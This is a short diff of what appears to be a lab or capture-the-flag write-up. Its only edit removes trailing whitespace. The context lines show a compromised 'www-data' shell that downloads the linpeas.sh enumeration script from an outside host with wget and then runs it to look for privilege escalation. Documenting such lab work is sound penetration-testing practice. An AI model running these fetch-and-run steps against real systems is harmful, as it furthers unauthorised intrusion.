@@ -158,7 +158,7 @@ www-data@gravity:/tmp$ wget http://192.168.45.189:9001/linux/enum/linpeas.sh
 Ran `linpeas.sh` to enumerate privilege escalation vectors:
 
 ```
-www-data@gravity:/tmp$ chmod +x linpeas.sh 
+www-data@gravity:/tmp$ chmod +x linpeas.sh
 www-data@gravity:/tmp$ ./linpeas.sh
 ```
 
